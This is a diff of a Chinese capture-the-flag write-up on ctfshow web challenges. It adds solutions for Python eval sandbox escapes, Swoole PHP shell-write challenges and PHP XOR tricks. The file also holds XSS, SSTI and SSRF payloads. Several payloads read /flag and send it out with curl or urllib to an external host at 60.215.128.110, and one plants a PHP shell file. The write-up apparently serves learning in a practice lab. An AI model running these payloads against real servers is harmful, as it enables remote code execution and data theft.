@@ -1,8 +1,3 @@
-﻿---
-title: "web入门"
-lastmod: 2026-06-17T14:40:44+08:00
-draft: false
----
 # 搭建服务器
 
 ```bash
@@ -1231,7 +1226,7 @@ content-type使用application/x-www-form-urlencoded，表示数据为表单格�
 
 HTTP\_X\_FORWARDED\_FOR是传入访问的ip，可以伪造，加在ua头中间，content-type前面
 
-使用时写X-Forwarded\_for:127.0.0.1
+使用时写X-Forwarded_for:127.0.0.1
 
 ## 260
 
@@ -1873,14 +1868,14 @@ echo '数据已接收（在宝塔文件管理中查看 cookie.txt）';
 
 ## 317
 
-被禁用了，但是还有其他的可以使用，比如说&lt;img >
+被禁用了，但是还有其他的可以使用，比如说<img >
 
 ```bash
 <img src=x οnerrοr=alert(1)>
 ```
 
 ## 318
-&lt;img> 被禁用了，但是body还能用
+<img> 被禁用了，但是body还能用
 
 ```bash
 <body onload=***>
@@ -1907,14 +1902,14 @@ cookie.txt中的内容太多了，需要手动清理一下，使用rm命令删�
 发现重启以后其实静态的数据还是在的
 
 ## 320
-<font style="color:rgb(77, 77, 77);">新增过滤空格,JavaScript支持注释，可以用注释来断开空格位置，这题试试svg标签（用于在网页中嵌入矢量图形）</font>
+新增过滤空格,JavaScript支持注释，可以用注释来断开空格位置，这题试试svg标签（用于在网页中嵌入矢量图形）
 
-<font style="color:rgb(77, 77, 77);"><svg/**/οnlοad=alert(1);></font>
+<svg/**/οnlοad=alert(1);>
 
-## <font style="color:rgb(77, 77, 77);">321-326</font>
-<font style="color:rgb(77, 77, 77);">同上，我甚至不知道过滤什么</font>
+## 321-326
+同上，我甚至不知道过滤什么
 
-## <font style="color:rgb(77, 77, 77);">327</font>
+## 327
 ![1763803895469-7ec382a3-20a1-47c9-95b8-87517d1be057.png](1763803895469-7ec382a3-20a1-47c9-95b8-87517d1be057-241227.png)
 
 收件人必须是admin，不然会出错
@@ -1979,7 +1974,7 @@ $('.laytable-cell-1-0-1').each(function(index,value){
 过程同上，区别就在更改了POST的传输方式
 
 ```bash
-<script>$.ajax({url:'http://127.0.0.1/api/change.php',type:'post',data:{p:'123'&#125;&#125;)</script>
+<script>$.ajax({url:'http://127.0.0.1/api/change.php',type:'post',data:{p:'123'}})</script>
 ```
 
 行了，直接通过
@@ -1995,7 +1990,7 @@ $('.laytable-cell-1-0-1').each(function(index,value){
 这个就是转账的包，可以根据这个转账写一个payload
 
 ```bash
-<script>$.ajax({url:'http://127.0.0.1/api/amount.php',type:'post',data:{u:'q',a:'9999'&#125;&#125;)</script>
+<script>$.ajax({url:'http://127.0.0.1/api/amount.php',type:'post',data:{u:'q',a:'9999'}})</script>
 ```
 
 之后直接购买就行了，如果不行就是靶场的问题，重新开一下靶场就行了
@@ -2391,7 +2386,7 @@ router.post('/',function(req,res,next){
 
 ##### 2、搭建本地网站
 
-###### <font style="color:rgb(0, 0, 0);">1. 创建项目文件夹</font>
+###### 1. 创建项目文件夹
 
 新建一个文件夹（如 `jwt-demo`），项目结构最终如下：
 
@@ -2404,7 +2399,7 @@ jwt-demo/          # 项目根目录
 └── package.json   # 依赖配置文件
 ```
 
-###### <font style="color:rgb(0, 0, 0);">2. 初始化项目 + 安装依赖</font>
+###### 2. 初始化项目 + 安装依赖
 
 打开 CMD，进入项目根目录（`cd 你的项目路径/jwt-demo`），执行以下命令：
 
@@ -2421,7 +2416,7 @@ npm install express jsonwebtoken cookie-parser fs-extra
 * `cookie-parser`：解析客户端 Cookie（让 `req.cookies` 生效）。
 * `fs-extra`：增强的文件操作（兼容原生 `fs`）。
 
-##### <font style="color:rgb(0, 0, 0);">3. 编写核心代码（app.js）</font>
+##### 3. 编写核心代码（app.js）
 
 在项目根目录创建 `app.js` 文件，复制以下代码（还原你提供的路由逻辑，补充必要依赖和配置）：
 
@@ -2438,11 +2433,11 @@ const app = express();
 const port = 3000; // 本地端口（可修改为 8080 等）
 ```
 
-##### <font style="color:rgb(0, 0, 0);">4. 放置密钥文件</font>
+##### 4. 放置密钥文件
 
 将之前生成的 `private.key` 和 `public.key` 两个文件，复制到项目的 `public` 文件夹中（确保路径正确：`jwt-demo/public/private.key`）。
 
-##### <font style="color:rgb(0, 0, 0);">5. 启动服务器</font>
+##### 5. 启动服务器
 
 在 CMD 中进入项目根目录，执行：
 
@@ -2457,7 +2452,7 @@ Local server started! Visit: http://localhost:3000
 POST request can be sent to: http://localhost:3000
 ```
 
-##### <font style="color:rgb(0, 0, 0);">6. 测试流程（验证功能）</font>
+##### 6. 测试流程（验证功能）
 
 ###### <font style="color:rgb(0, 0, 0);">1：访问 GET 路由（获取 JWT 令牌）</font>
 
@@ -2471,7 +2466,7 @@ POST request can be sent to: http://localhost:3000
 
 搭建网站好后就可以了
 
-web350
+## web350
 
 这个题也考JWT的三种常见的攻击方式之一把非对称算法 RS256 改为对称算法 HS256，用泄露的公钥签名数据，服务器尝试用公钥作为 secret 验证签名。也就是CVE-2016-5431漏洞
 
@@ -2885,7 +2880,7 @@ gopher://127.0.0.1:6379/_%25%32%41%31%25%30%44%25%30%41%25%32%34%38%25%30%44%25%
 用x代替就行了
 
 ```php
-?name=&#123;&#123;x.__init__.__globals__[request.args.a].eval(request.args.b)&#125;&#125;&a=__builtins__&b=__import__('os').popen('cat /flag').read()
+?name={{x.__init__.__globals__[request.args.a].eval(request.args.b)}}&a=__builtins__&b=__import__('os').popen('cat /flag').read()
 ```
 
 ## 364
@@ -2895,7 +2890,7 @@ gopher://127.0.0.1:6379/_%25%32%41%31%25%30%44%25%30%41%25%32%34%38%25%30%44%25%
 可以使用cookie的方式直接写进去
 
 ```php
-?name=&#123;&#123;x.__init__.__globals__[request.cookies.x1].eval(request.cookies.x2)&#125;&#125;
+?name={{x.__init__.__globals__[request.cookies.x1].eval(request.cookies.x2)}}
 ```
 
 ```php
@@ -2915,7 +2910,7 @@ x1=__builtins__;x2=__import__('os').popen('cat /flag').read()
 至于shell的代码不能用"",直接cookie传参就行了
 
 ```php
-&#123;&#123;x.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(132).__init__.__globals__.popen(request.cookies.a)&#125;&#125;
+{{x.__class__.__bases__.__getitem__(0).__subclasses__().__getitem__(132).__init__.__globals__.popen(request.cookies.a)}}
 a tac /flag
 ```
 
@@ -2939,7 +2934,7 @@ attr("**base**") 的作用相当于\_\_base\_\_
 
 可以利用其他的语句
 
-<code>?name=&#123;&#123;lipsum.__globals__.os.popen(request.values.a).read()&#125;&#125;&a =cat /flag</code>这里含有下划线的部分就是`lipsum.__globals__`这一部分
+<code>?name={{lipsum.__globals__.os.popen(request.values.a).read()}}&a =cat /flag</code>这里含有下划线的部分就是`lipsum.__globals__`这一部分
 
 `(lipsum | attr(request.values.b))`
 
@@ -2950,7 +2945,7 @@ attr("**base**") 的作用相当于\_\_base\_\_
 通过利用get请求将含有下划线的通过b传入就可以绕过过滤，再通过attr的方式返回一个属性而不返回项目
 
 ```php
-?name=&#123;&#123;(lipsum | attr(request.values.b)).os.popen(request.values.a).read()&#125;&#125;&a=cat /flag&b=__globals__
+?name={{(lipsum | attr(request.values.b)).os.popen(request.values.a).read()}}&a=cat /flag&b=__globals__
 ```
 
 <code><font style="color:rgba(0, 0, 0, 0.85);">lipsum</font></code><font style="color:rgba(0, 0, 0, 0.85);">是一个 Python 模块（第三方库），每个模块在加载时会创建一个</font>**全局命名空间字典**<font style="color:rgba(0, 0, 0, 0.85);">（即</font><code><font style="color:rgba(0, 0, 0, 0.85);">模块名.__globals__</font></code><font style="color:rgba(0, 0, 0, 0.85);">），这个字典中存储了模块内定义 / 导入的所有变量、函数、类和模块引用。</font>
@@ -2966,16 +2961,16 @@ attr("**base**") 的作用相当于\_\_base\_\_
 但是感觉其实只要不过滤`request`就不需要担心，可以从`request`中获取
 
 ```php
-?name=&#123;&#123;(lipsum|attr(request.values.a)).get(request.values.b).popen(request.values.c).read()&#125;&#125;&a=__globals__&b=os&c=cat /flag
+?name={{(lipsum|attr(request.values.a)).get(request.values.b).popen(request.values.c).read()}}&a=__globals__&b=os&c=cat /flag
 ```
 
 我应该早点发现的，cookie方法被禁用了，所以一直拿不出数据来
 
 ## 368
 
-这一次过滤了请求了request，但是只限于再&#123;&#123;&#125;&#125;这个里面，就很神奇，使用&#123;%%&#125;就能绕过
+这一次过滤了请求了request，但是只限于再{{}}这个里面，就很神奇，使用{%%}就能绕过
 
-上一道题目的payload直接把{}换成&#123;%%&#125;就行了
+上一道题目的payload直接把{}换成{%%}就行了
 
 ## 369
 
@@ -2983,25 +2978,25 @@ attr("**base**") 的作用相当于\_\_base\_\_
 
 ```php
 ?name=
-&#123;% set po=dict(po=a,p=a)|join%&#125;
-&#123;% set a=(()|select|string|list)|attr(po)(24)%&#125;
-&#123;% set ini=(a,a,dict(init=a)|join,a,a)|join()%&#125;
-&#123;% set glo=(a,a,dict(globals=a)|join,a,a)|join()%&#125;
-&#123;% set geti=(a,a,dict(getitem=a)|join,a,a)|join()%&#125;
-&#123;% set built=(a,a,dict(builtins=a)|join,a,a)|join()%&#125;
-&#123;% set x=(q|attr(ini)|attr(glo)|attr(geti))(built)%&#125;
-&#123;% set chr=x.chr%&#125;
-&#123;% set file=chr(47)%2bchr(102)%2bchr(108)%2bchr(97)%2bchr(103)%&#125;
-&#123;%print(x.open(file).read())%&#125;
+{% set po=dict(po=a,p=a)|join%}
+{% set a=(()|select|string|list)|attr(po)(24)%}
+{% set ini=(a,a,dict(init=a)|join,a,a)|join()%}
+{% set glo=(a,a,dict(globals=a)|join,a,a)|join()%}
+{% set geti=(a,a,dict(getitem=a)|join,a,a)|join()%}
+{% set built=(a,a,dict(builtins=a)|join,a,a)|join()%}
+{% set x=(q|attr(ini)|attr(glo)|attr(geti))(built)%}
+{% set chr=x.chr%}
+{% set file=chr(47)%2bchr(102)%2bchr(108)%2bchr(97)%2bchr(103)%}
+{%print(x.open(file).read())%}
 ```
 
-#### <font style="color:rgb(0, 0, 0);">1.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set po=dict(po=a,p=a)|join%&#125;`
+#### <font style="color:rgb(0, 0, 0);">1.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set po=dict(po=a,p=a)|join%}`
 
 * `dict(po=a,p=a)`：创建字典`{'po': a, 'p': a}`（此时`a`尚未定义，值为`None`）。
 * `|join`：将字典的键拼接成字符串 → `'pop'`（字典`join`会拼接键，而非值）。
 * 最终`po = 'pop'`（后续用于调用`list.pop()`方法）。
 
-#### <font style="color:rgb(0, 0, 0);">2.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set a=(()|select|string|list)|attr(po)(24)%&#125;`
+#### <font style="color:rgb(0, 0, 0);">2.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set a=(()|select|string|list)|attr(po)(24)%}`
 
 这一步是**获取字符**<code>**'_'**</code>，拆解：
 
@@ -3012,27 +3007,27 @@ attr("**base**") 的作用相当于\_\_base\_\_
 * `|attr(po)(24)`：`attr(po)`即`attr('pop')`，调用列表的`pop(24)`方法（取列表第 24 个元素并删除）。
   * 迭代器字符串的第 24 个字符通常是`'_'`（下划线），因此`a = '_'`。
 
-#### <font style="color:rgb(0, 0, 0);">3.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set ini=(a,a,dict(init=a)|join,a,a)|join()%&#125;`
+#### <font style="color:rgb(0, 0, 0);">3.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set ini=(a,a,dict(init=a)|join,a,a)|join()%}`
 
 * `a='_'`，`dict(init=a)|join`拼接字典键得`'init'`。
 * 拼接结果：`'_' + '_' + 'init' + '_' + '_'` → `ini = '__init__'`（Python 对象的初始化方法名）。
 
-#### <font style="color:rgb(0, 0, 0);">4.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set glo=(a,a,dict(globals=a)|join,a,a)|join()%&#125;`
+#### <font style="color:rgb(0, 0, 0);">4.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set glo=(a,a,dict(globals=a)|join,a,a)|join()%}`
 
 * `dict(globals=a)|join`拼接键得`'globals'`。
 * 拼接结果：`'__globals__'`（模块 / 函数的全局命名空间属性）。
 
-#### <font style="color:rgb(0, 0, 0);">5.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set geti=(a,a,dict(getitem=a)|join,a,a)|join()%&#125;`
+#### <font style="color:rgb(0, 0, 0);">5.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set geti=(a,a,dict(getitem=a)|join,a,a)|join()%}`
 
 * `dict(getitem=a)|join`拼接键得`'getitem'`。
 * 拼接结果：`'__getitem__'`（Python 的索引访问魔法方法，等价于`[]`）。
 
-#### <font style="color:rgb(0, 0, 0);">6.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set built=(a,a,dict(builtins=a)|join,a,a)|join()%&#125;`
+#### <font style="color:rgb(0, 0, 0);">6.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set built=(a,a,dict(builtins=a)|join,a,a)|join()%}`
 
 * `dict(builtins=a)|join`拼接键得`'builtins'`。
 * 拼接结果：`'__builtins__'`（Python 的内置模块，包含`open`、`eval`等函数）。
 
-#### <font style="color:rgb(0, 0, 0);">7.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set x=(q|attr(ini)|attr(glo)|attr(geti))(built)%&#125;`
+#### <font style="color:rgb(0, 0, 0);">7.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set x=(q|attr(ini)|attr(glo)|attr(geti))(built)%}`
 
 这一步是**获取**<code>**__builtins__**</code>**模块**，拆解：
 
@@ -3043,16 +3038,16 @@ attr("**base**") 的作用相当于\_\_base\_\_
 * `(built)`：调用`__getitem__('__builtins__')` → 从全局字典中取出`__builtins__`模块。
 * 最终`x = __builtins__`（Python 内置对象集合）。
 
-#### <font style="color:rgb(0, 0, 0);">8.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set chr=x.chr%&#125;`
+#### <font style="color:rgb(0, 0, 0);">8.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set chr=x.chr%}`
 
 * `x.chr`即`__builtins__.chr` → 获取`chr()`函数（将 ASCII 码转为字符）。
 
-#### <font style="color:rgb(0, 0, 0);">9.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;% set file=chr(47)%2bchr(102)%2bchr(108)%2bchr(97)%2bchr(103)%&#125;`
+#### <font style="color:rgb(0, 0, 0);">9.</font><font style="color:rgb(0, 0, 0);"> </font>`{% set file=chr(47)%2bchr(102)%2bchr(108)%2bchr(97)%2bchr(103)%}`
 
 * `chr(47)` → `'/'`，`chr(102)`→`'f'`，`chr(108)`→`'l'`，`chr(97)`→`'a'`，`chr(103)`→`'g'`。
 * `%2b`是 URL 编码的`+`（拼接字符串），最终`file = '/flag'`。
 
-#### <font style="color:rgb(0, 0, 0);">10.</font><font style="color:rgb(0, 0, 0);"> </font>`&#123;%print(x.open(file).read())%&#125;`
+#### <font style="color:rgb(0, 0, 0);">10.</font><font style="color:rgb(0, 0, 0);"> </font>`{%print(x.open(file).read())%}`
 
 * `x.open`即`__builtins__.open` → 打开文件`/flag`。
 * `.read()`读取文件内容并通过`print`输出 → 最终获取`/flag`的内容。
@@ -4487,4 +4482,589 @@ def app_index():
 
 if __name__=="__main__":
     app.run(host='0.0.0.0',port=80)
+```
+## 444
+直接给了你一个py文件，打开看一下写的是什么
+```python
+from flask import Flask
+from flask import request
+import re
+app = Flask(__name__)
+def Q2B(uchar):
+    inside_code = ord(uchar)
+    if inside_code == 0x3000:
+        inside_code = 0x0020
+    else:
+        inside_code -= 0xfee0
+    if inside_code < 0x0020 or inside_code > 0x7e:
+        return uchar
+    return chr(inside_code)
+
+def stringQ2B(ustring):
+    return "".join([Q2B(uchar) for uchar in ustring])
+
+@app.route('/',methods=['POST', 'GET'])
+
+def app_index():
+    if request.method == 'POST':
+        code = request.form['code']
+        if code:
+            code = stringQ2B(code)
+            if '\\u' in code:
+                return 'hacker?'
+            if '\\x' in code:
+                return 'hacker?'
+            reg = re.compile(r'os|open|system|read|eval|builtins|curl|_|getattr|{|\'|"|\+|[0-9]|request|len')
+            if reg.search(code)==None:
+                return eval(code)
+    return 'where is flag?<!-- /?code -->'
+
+if __name__=="__main__":
+    app.run(host='0.0.0.0',port=80)
+```
+先打开网页，查看一下能用什么
+先输入
+```
+code=str(globals())
+```
+输出：
+```
+{'__name__': '__main__', '__doc__': None, '__package__': None, '__loader__': <_frozen_importlib_external.SourceFileLoader object at 0x7f1624dceb80>, '__spec__': None, '__annotations__': {}, '__builtins__': , '__file__': '/app/app.py', '__cached__': None, 'Flask': , 'request': , 're': , 'app': , 'Q2B': , 'stringQ2B': , 'app_index': }
+```
+和之前一样，通过`list(globals().keys())[10]`拿到第十个需要过滤的字符串，然后过滤
+感觉可以-6，尝试一下
+```
+list(globals().keys())[-True-True-True-True-True-True]
+```
+能工作
+先掏出我们的祖传payload
+```
+POST
+code=str(exec(request.args.get(request.method)))
+
+GET
+POST=import os;os.system('curl -k https://60.215.128.110:44202/1.php?p=`cat /flag`')
+```
+把request更换成`list(globals().keys())[-True-Ture-True-True-Ture-True]`
+不对，过滤了os
+但是我们是放在GET里的，应该不重要
+经过检查发现这个payload是错误的，因为这个只能输出一个request字符串，而不是globals里面的这个request对象，所以我们应该写成
+```
+globals()[list(globals().keys())[-True-True-True-True-True-True]]
+```
+那么最终payload
+```
+POST
+code=str(exec(globals()[list(globals().keys())[-True-True-True-True-True-True]].args.get(globals()[list(globals().keys())[-True-True-True-True-True-True]].method)))
+
+GET
+?POST=import os;os.system('curl -k https://60.215.128.110:44202/1.php?p=`cat /flag`')
+```
+## 445
+查看下载的源代码，删除了两个属性
+```python
+del os.system
+del os.popen
+```
+所以我们代码执行还是能按照刚才的方式执行代码，但是触发就需要另外找条件触发、
+但是我们都直接拿到了执行的权限，为什么不重新把这两个加载进来呢
+简单介绍一下reload，reload 是 Python 中用于重新加载已导入模块的函数。
+作用
+- Python 的模块在导入时会被缓存，后续再次导入同一模块时不会重新执行模块代码，而是直接使用缓存
+- reload 函数可以让已经导入的模块重新执行代码，更新模块内容（相当于“刷新”模块），适合在开发或调试时修改代码后即时生效，而不需要重启程序
+使用方
+- Python 2 中 reload() 是内置函数，可以直接调用
+- Python 3 中，reload() 被移到 importlib 模块中，需要先导入使用
+```python
+from importlib import reload;
+reload(os);
+```
+直接用是不对的，因为request的位置被放到了倒数第七个
+所以把上面一道题目的payload的-True增加一个就行了
+```
+POST:
+code=str(exec(globals()[list(globals().keys())[-True-True-True-True-True-True-True]].args.get(globals()[list(globals().keys())[-True-True-True-True-True-True-True]].method)))
+
+GET:
+?POST=from importlib import reload;reload(os);os.system('curl -k https://60.215.128.110:44202/1.php?p=`cat /flag`')
+```
+## 446
+```python
+del os.system
+del os.popen
+del imp.reload
+```
+你过滤了吗？你没有完全过滤
+`imp` 是 Python 早期用于动态加载模块的内置模块，在 Python 3.4 之后，`imp` 模块已被废弃，不再推荐使用，而是被更强大的 `importlib` 模块所取代
+直接用上面一道题的payload，但是发现不行
+request的位置又被换了，那就重新找，倒数第九个
+我的评价是可以用正着数了
+```
+POST:
+code=str(exec(globals()[list(globals().keys())[-True-True-True-True-True-True-True-True-True]].args.get(globals()[list(globals().keys())[-True-True-True-True-True-True-True-True-True]].method)))
+
+GET:
+?POST=from importlib import reload;reload(os);os.system('curl -k https://60.215.128.110:44202/1.php?p=`cat /flag`')
+```
+## 447
+```python
+import re
+import os
+import imp
+del os.system
+del os.popen
+del imp.reload
+import subprocess
+del subprocess.Popen
+del subprocess.call
+del subprocess.run
+del subprocess.getstatusoutput
+del subprocess.getoutput
+del subprocess.check_call
+del subprocess.check_output
+import timeit
+del timeit.timeit
+```
+增加了这些东西，但是没有卵用
+我换成正数了，倒数有点难受
+注意一下正数时后的个数就行，最好str看一下确定一下
+```
+POST:
+code=str(exec(globals()[list(globals().keys())[True-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)]].args.get(globals()[list(globals().keys())[True-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)]].method)))
+
+GET:
+?POST=from importlib import reload;reload(os);os.system('curl -k https://60.215.128.110:44202/1.php?p=`cat /flag`')
+```
+## 448
+```python
+import os
+import imp
+del os.system
+del os.popen
+del imp.reload
+import subprocess
+del subprocess.Popen
+del subprocess.call
+del subprocess.run
+del subprocess.getstatusoutput
+del subprocess.getoutput
+del subprocess.check_call
+del subprocess.check_output
+import timeit
+del timeit.timeit
+```
+这一段换成了下面这一段
+```python
+import sys 
+sys.modules['os']=None
+sys.modules['imp']=None
+sys.modules['subprocess']=None
+sys.modules['socket']=None
+sys.modules['timeit']=None
+sys.modules['platform']=None
+```
+题把好多模块都设置为None，sys.modules 是一个字典，记录了所有已加载的模块。键为模块名，值为模块对象
+将 sys.modules[‘模块名’] 设为 None，可以让 Python 认为该模块已被加载，但实际值为 None。这会导致后续 import 该模块时，不再真正加载，而是返回 None（或者报错）
+可以通过shutil这个库的复制文件功能把os.py文件复制一份，然后重新引用应该就行
+但是这一道题目的库文件的位置应该是默认的，不然不能从其他的方法知道
+GET传入
+```
+?POST=import shutil;shutil.copy('/usr/local/lib/python3.8/os.py','a.py');import a;a.system('curl -k https://60.215.128.110:44202/1.php?p=`cat /flag`')
+```
+这道题目里面依赖的库没有变化，所以request还是正常获取
+POST传入
+```
+code=str(exec(globals()[list(globals().keys())[True-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)]].args.get(globals()[list(globals().keys())[True-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)]].method)))
+```
+## 449
+```python
+import sys 
+sys.modules['os']=None
+sys.modules['imp']=None
+sys.modules['subprocess']=None
+sys.modules['socket']=None
+sys.modules['timeit']=None
+sys.modules['platform']=None
+sys.modules['sys']=None
+
+app = Flask(__name__)
+sys.modules['importlib']=None
+del sys
+```
+他把sys都删除掉了，然后又把reload给ban掉了，两头堵
+直接使用a=open('/flag').read()进行读取
+这个是python的内置函数，并不需要任何的引用
+然后使用urllib来发送函数
+- urllib.request：用于打开和读取 URL，发送 HTTP/HTTPS 请求，并获取响应内容
+- urllib.error：包含 urllib.request 相关的异常处理，如请求失败时的错误
+- urllib.parse：用于解析 URL，包括分解和构造 URL 的各个部分
+- urllib.robotparser：解析和处理网站的 robots.txt 文件，判断哪些网页允许爬取
+```
+a=open('/flag').read();
+from urllib.request import urlopen;
+urlopen('http://你的vps地址:端口?p='%2Ba)
+```
+这个是题解给我的解法，需要用url编码把+编辑出来
+但是我感觉其实{}包含也是可以的，尝试一下
+```
+code=str(exec(globals()[list(globals().keys())[True-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)]].args.get(globals()[list(globals().keys())[True-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)-(-True)]].method)))
+```
+等会，flag出不来，问题在我的vps使用的是https协议，不能用http协议，所以需要更换一下urlopen的写法
+```
+?POST=a=open('/flag').read();import ssl;from urllib.request import urlopen;ctx=ssl._create_unverified_context();urlopen('https://60.215.128.110:44202/1.php?p='%2Ba,context=ctx)
+```
+成功了，甚至是有{}的
+因为没有经过shell语言的过滤，所以是有{}的
+这一段中的ctx相当于告诉python你不用在意这个证书，也不用校验对方的证书是否合法，直接用就行了
+# 其他-另类RCE
+## 450
+```php
+<?php
+highlight_file(__FILE__);
+$ctfshow=$_GET['ctfshow'];
+if(preg_match('/^[a-z]+[\^][a-z]+[\^][a-z]+$/', $ctfshow)){
+    eval("($ctfshow)();");
+}
+```
+他要长得像`abc^abc^abc`
+众所周知，一个字符异或他自己是0
+一个字符异或0是他自己
+所以直接`phpinfo^phpinfo^phpinfo`
+## 451
+```php
+<?php  
+highlight_file(__FILE__);  
+$ctfshow=$_GET['ctfshow'];  
+if(preg_match('/^[a-z]+[\^][a-z]+[\^][a-z]+$/', $ctfshow)){  
+    if(!preg_match('/phpinfo/', $ctfshow)){  
+        eval("($ctfshow)();");  
+    }  
+}
+```
+不能出现phpinfo，但是要求全是字母，还有两个^
+那没办法了，只能自己构建一个了
+根据刚才的算法，只要把phpinfo平均分到各个字符串里就行了
+```
+ahpinfo^ahpibfo^phpibfo
+``` 
+## 452
+```php
+<?php    
+highlight_file(__FILE__);  
+$ctfshow=$_GET['ctfshow'];    
+if(!preg_match('/\'|\"|[0-9]|\{|\[|\~|\^|phpinfo|\$/i', $ctfshow)){  
+    eval($ctfshow);  
+}
+```
+不能出现数字，不能出现异或，不能出现取反，但是没有过滤直接执行代码
+不能用'和"，那就用\`
+这个是一个在php.ini里面的配置
+更改了这个配置就行
+## 453
+```
+/ctf/show?s=XXX file_get_contents($_POST['s'])
+```
+注释里面写的这个有点诡异
+get传入/ctf/show?s=XXX，POST传入文件
+先写一个index.php查看源文件内容防止瞎猜
+```php
+<?php
+
+$http = new Swoole\Http\Server('0.0.0.0', 80);
+
+$http->on('start', function ($server) {
+    echo "Swoole http server is started at http://0.0.0.0:80\n";
+});
+
+$http->on('request', function ($request, $response) {
+    list($controller, $action) = explode('/', trim($request->server['request_uri'], '/'));
+    $route = array('ctf');
+    $method = array('show','file','exec');
+    if(in_array($controller, $route) && in_array($action, $method)){
+    	(new $controller)->$action($request, $response);
+    }else{
+    	 $response->end('<h3>where is flag?</h3><!--/ctf/show?s=XXX  file_get_contents($_POST[\'s\'])-->');
+    }
+    
+});
+$http->start();
+
+class ctf{
+	public function show($request,$response){
+		 $response->header('Content-Type', 'text/html; charset=utf-8');
+		 $s=$request->post['s'];
+		 if(isset($s)){
+		 	$response->end(file_get_contents($s));
+		 }else{
+		 	$response->end('s not found');
+		 }
+	}
+	public function file($request,$response){
+ 		 $response->header('Content-Type', 'text/html; charset=utf-8');
+		 $s=$request->post['s'];
+		 if(isset($s)){
+		 	file_put_contents('shell.php', $s);
+		 	$response->end('file write done in /var/www/shell.php');
+		 }else{
+		 	$response->end('s not found');
+		 }
+	}
+	public function exec($request,$response){
+		system('php shell.php');
+		$response->end('command exec done');
+	}
+}
+
+```
+也就是我们访问路径`/ctf/file`，然后POST传入内容，就会被写进`shell.php`。接着再访问路径`/ctf/exec`就可以执行`shell.php`的代码
+
+同样的，我们用curl外带执行系统命令即可
+再传出的时候可能遇到显示只能显示第一行，如果换行的话不会显示，这种情况下通过 | base64进行base64编码然后输出，这样子输出一定是一行的
+最终的payload长这个样子：
+```php
+<?php system('curl -k https://60.215.128.110:44202/1.php?p=`cat f* | base64 `');?>
+```
+## 454
+```php
+
+<?php
+
+/*
+# -*- coding: utf-8 -*-
+# @Author: h1xa
+# @Date:   2021-02-04 22:43:04
+# @Last Modified by:   h1xa
+# @Last Modified time: 2021-02-05 03:36:52
+# @email: h1xa@ctfer.com
+# @link: https://ctfer.com
+
+*/
+
+
+$http = new Swoole\Http\Server('0.0.0.0', 80);
+
+$http->on('start', function ($server) {
+    echo "Swoole http server is started at http://0.0.0.0:80\n";
+});
+
+$http->on('request', function ($request, $response) {
+    list($controller, $action) = explode('/', trim($request->server['request_uri'], '/'));
+    $route = array('ctf');
+    $method = array('show','file','include');
+    if(in_array($controller, $route) && in_array($action, $method)){
+    	(new $controller)->$action($request, $response);
+    }else{
+    	 $response->end('<h3>where is flag?</h3><!--/ctf/show?s=XXX  file_get_contents($_POST[\'s\'])-->');
+    }
+    
+});
+$http->start();
+
+class ctf{
+	public function show($request,$response){
+		 $response->header('Content-Type', 'text/html; charset=utf-8');
+		 $s=$request->post['s'];
+		 if(isset($s)){
+		 	$response->end(file_get_contents($s));
+		 }else{
+		 	$response->end('s not found');
+		 }
+	}
+	public function file($request,$response){
+ 		 $response->header('Content-Type', 'text/html; charset=utf-8');
+		 $s=$request->post['s'];
+		 if(isset($s)){
+		 	file_put_contents('shell.php', $s);
+		 	$response->end('file write done in /var/www/shell.php');
+		 }else{
+		 	$response->end('s not found');
+		 }
+	}
+	public function include($request,$response){
+		include('shell.php');
+		$response->end('include done');
+	}
+}
+```
+和上面一道题目没有什么区别，唯一的区别是把触发的方法从exec文件夹换成了include文件夹
+GET：
+```
+ctf/file
+```
+POST：
+```
+s=<?php system('curl -k https://60.215.128.110:44202/1.php?p=`cat f* | base64 `');?>
+```
+
+然后GET:
+```
+ctf/include
+```
+## 455
+```php
+public function reload($request,$response){
+		global $http;
+		$http->reload();
+		$response->end('reload done');
+	}
+```
+多了一个reload函数，但是并没有什么实际用处
+
+## 456
+更改了end的输出，当作没有
+
+## 457
+```php
+<?php
+
+/*
+# -*- coding: utf-8 -*-
+# @Author: h1xa
+# @Date:   2021-02-06 01:58:32
+# @Last Modified by:   h1xa
+# @Last Modified time: 2021-02-06 12:19:36
+# @email: h1xa@ctfer.com
+# @link: https://ctfer.com
+
+*/
+
+highlight_file(__FILE__);
+error_reporting(0);
+include('flag.php');
+abstract class user{
+    public  $username;
+    public  $password;
+    function __construct($u,$p){
+        $this->username=$u;
+        $this->password=$p;
+    }
+    abstract  public  function check();
+}
+
+class visitor extends user{
+    public  function check(){
+        return ($this->username!=='admin' && $this->password!=='admin888');
+    }
+}
+
+class admin extends user{
+    public  function check(){
+        $u= call_user_func($this->password);
+        return $u=='admin';
+    }
+}
+
+
+$u=$_GET['u'];
+$p=$_GET['p'];
+
+if(isset($u)&&isset($p)){
+    if((new visitor($u,$p))->check()){
+        die('welcome visitor :'.$u);
+    }
+    if((new admin($u,$p))->check()){
+        die('welcome admin :'.$u.' flag is :'.$flag);
+    }
+}
+```
+这里对比的是"admin"和你的函数运行的值
+这里因为用的是松散比较，所以只需要执行一个能返回布尔值为true的就行
+但是其实找一个返回整型为0的也行
+## 458
+这道题目换成了强比较，要求返回的值一定是admin
